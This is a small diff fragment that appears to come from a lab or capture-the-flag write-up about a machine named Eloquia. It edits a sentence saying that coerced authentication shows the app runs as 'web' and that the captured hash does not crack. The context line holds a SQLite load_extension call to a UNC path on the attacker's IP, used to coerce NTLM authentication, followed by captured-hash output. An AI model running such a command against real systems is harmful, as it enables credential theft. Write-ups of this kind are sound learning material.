@@ -249,4 +249,5 @@ SELECT load_extension('\\10.10.14.183\test','DllMain')
 [*] Skipping previously captured hash for ELOQUIA\web
 ```
 
-So i coerced auth to my machine and it shows the app is running as `e`
+So i coerced auth to my machine and it shows the app is running as `web` but this hash also does not crack!
+
